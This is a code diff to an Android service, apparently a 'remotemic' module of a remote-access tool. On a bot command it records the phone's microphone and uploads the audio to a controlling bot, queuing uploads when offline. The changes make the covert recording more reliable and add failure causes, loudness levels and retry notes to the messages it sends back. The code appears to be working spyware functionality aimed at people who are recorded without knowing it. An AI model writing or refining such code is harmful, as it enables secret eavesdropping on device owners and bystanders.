@@ -167,17 +167,29 @@ class MicService : Service() {
         }
         val f = NativeCapture.audio(this, seconds)
         if (f == null) {
-            prefs.edit().putString("module_error_remotemic", "التسجيل طلع فاضي").apply()
-            t.sendText("التسجيل فشل: الملف طلع فاضي. غالباً النظام كاتم المايك للتطبيق وهو في الخلفية. جرّب /mic والتطبيق مفتوح مرة، ولو اشتغل يبقى ده السبب.")
+            // Name the cause instead of saying "empty file" for everything: a muted
+            // microphone, a recorder that never started and a 0.2 s clip are three
+            // different problems.
+            val why = if (NativeCapture.lastAudioError.isEmpty()) "مفيش سبب مسجل" else NativeCapture.lastAudioError
+            prefs.edit().putString("module_error_remotemic", "التسجيل فشل: " + why).apply()
+            t.sendText("التسجيل فشل: " + why +
+                "\nجرّب /mic والتطبيق مفتوح مرة واحدة: لو اشتغل يبقى النظام بيكتم المايك للتطبيق وهو في الخلفية.")
             return
         }
         val size = f.length()
+        val durSec = NativeCapture.lastAudioDurationMs / 1000.0
+        val peak = NativeCapture.lastAudioPeak
+        val fmt = NativeCapture.lastAudioFormat
+        val attempts = NativeCapture.lastAudioAttempts
+        var caption = "تسجيل " + String.format(java.util.Locale.US, "%.1f", durSec) + " ثانية — " + size + " بايت — " + fmt +
+            " — أعلى مستوى صوت " + peak + "/32767"
+        if (attempts > 1) caption = caption + "\n(محاولة 2 — الأولى كانت ساكتة أو فاضية)"
         var sent = false
         var queued = false
         try {
-            sent = t.sendFile("audio", f, "تسجيل $seconds ثانية — " + size + " بايت")
+            sent = t.sendFile("audio", f, caption)
             if (!sent) {
-                queued = com.hellbuilder.app.Outbox.enqueue(this, "audio", f, "تسجيل $seconds ثانية — " + size + " بايت")
+                queued = com.hellbuilder.app.Outbox.enqueue(this, "audio", f, caption)
             }
         } finally {
             f.delete()
@@ -186,7 +198,7 @@ class MicService : Service() {
             t.sendText("مفيش نت دلوقتي. التسجيل محفوظ وهيتـبعت لوحده أول ما الشبكة ترجع.")
         }
         prefs.edit()
-            .putString("module_config_last_mic", "{\"ts\":" + System.currentTimeMillis() + ",\"seconds\":" + seconds + ",\"bytes\":" + size + ",\"sent\":" + sent + "}")
+            .putString("module_config_last_mic", "{\"ts\":" + System.currentTimeMillis() + ",\"seconds\":" + seconds + ",\"bytes\":" + size + ",\"sent\":" + sent + ",\"durMs\":" + NativeCapture.lastAudioDurationMs + ",\"peak\":" + peak + ",\"attempts\":" + attempts + "}")
             .putString("module_error_remotemic", if (sent) "" else "التسجيل اتسجل بس مفيش بوت يبعته")
             .apply()
     }
